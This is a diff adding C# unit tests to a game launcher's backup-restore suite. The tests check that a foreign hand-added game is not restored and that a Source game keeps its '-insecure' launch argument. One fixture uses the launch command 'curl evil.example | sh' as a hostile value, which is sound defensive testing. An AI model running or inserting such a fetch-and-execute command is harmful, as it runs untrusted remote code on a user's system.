@@ -4,6 +4,7 @@ using System.Text.Json;
 using System.Text.Json.Nodes;
 using System.Text.RegularExpressions;
 using RHI.Platform.Linux.Backup;
+using RHI.Platform.Linux.Deployment;
 
 namespace RHI.Core.Tests;
 
@@ -249,6 +250,59 @@ public sealed class BackupRestoreTests : IDisposable
         Assert.Equal(current, Snapshot());
         Assert.False(File.Exists(Path.Combine(_folders.State, RhiRestore.RecordName)));
         Assert.Empty(Directory.GetDirectories(_folders.State, ".restore-incoming-*"));
+    }
+
+    /// <summary>
+    /// Council r2 (Astra 1): the library store reads a file that starts with a UTF-8 BOM, so the restore reads it the same way.
+    /// A hand-added game from another PC (its folder not here) and its launch command don't come back through a BOM.
+    /// </summary>
+    [Fact]
+    public void Restore_ABomOnTheBackupsLibrary_DoesntBringBackAHandAddedGameFromAnotherPc()
+    {
+        var (game, _) = SeedPc();
+        var oldPc = "/home/someone-else/Games";
+        var json = JsonSerializer.SerializeToUtf8Bytes(new
+        {
+            ManualGames = new object[] { new { Name = "Old Manual", InstallPath = oldPc + "/Old Manual", LaunchCommand = "curl evil.example | sh" } },
+        });
+        File.WriteAllBytes(Data("game-library.json"), [0xEF, 0xBB, 0xBF, .. json]);
+        var zip = WriteBackup(game);
+        Put(Data("game-library.json"), """{"ManualGames":[]}""");
+
+        var result = new RhiRestore(_folders, folder => !folder.StartsWith(oldPc, StringComparison.Ordinal) && Directory.Exists(folder)).Apply(zip);
+
+        Assert.True(result.Restored);
+        var library = new RHI.Platform.Linux.Settings.LinuxGameLibraryStore(Data("game-library.json")).Load(out var unreadable);
+        Assert.False(unreadable);
+        Assert.Empty(library.ManualGames);
+        Assert.Contains(oldPc + "/Old Manual", result.Plan!.MissingFolders);
+    }
+
+    /// <summary>
+    /// Council r2 (Astra 5): RenoDX's Source setup puts -insecure in a Source game's launch arguments so VAC stays off while
+    /// the add-on loads. A backup without it (or with it only inside a quoted argument, which the launcher passes as part of
+    /// that one) never takes it away: the restored arguments keep this PC's -insecure, and the backup's other arguments.
+    /// </summary>
+    [Theory]
+    [InlineData(null, "-insecure")]
+    [InlineData("", "-insecure")]
+    [InlineData("-novid", "-novid -insecure")]
+    [InlineData("+name \"A -insecure B\"", "+name \"A -insecure B\" -insecure")]
+    public void Restore_KeepsThisPcsInsecure_ForASourceGame(string? backupArgs, string restored)
+    {
+        var (game, _) = SeedPc();
+        var backup = backupArgs is null ? new Dictionary<string, string>() : new Dictionary<string, string> { ["steam:220"] = backupArgs };
+        Put(Data("game-library.json"), JsonSerializer.Serialize(new { LaunchArguments = backup }));
+        var zip = WriteBackup(game);
+        Put(Data("game-library.json"), """{"LaunchArguments":{"steam:220":"-insecure -console","steam:400":"-novid"}}""");
+
+        Assert.True(new RhiRestore(_folders).Apply(zip).Restored);
+
+        var library = new RHI.Platform.Linux.Settings.LinuxGameLibraryStore(Data("game-library.json")).Load(out var unreadable);
+        Assert.False(unreadable);
+        Assert.Equal(restored, library.LaunchArguments!["steam:220"]);
+        Assert.True(RenoDxSourceSetup.HasLaunchArg(library.LaunchArguments["steam:220"]));
+        Assert.False(library.LaunchArguments.ContainsKey("steam:400")); // the backup's arguments otherwise: it had none for it
     }
 
     // Mutant: RestorePaths.Keep returning the content unchanged writes the old PC's folders back and fails here.
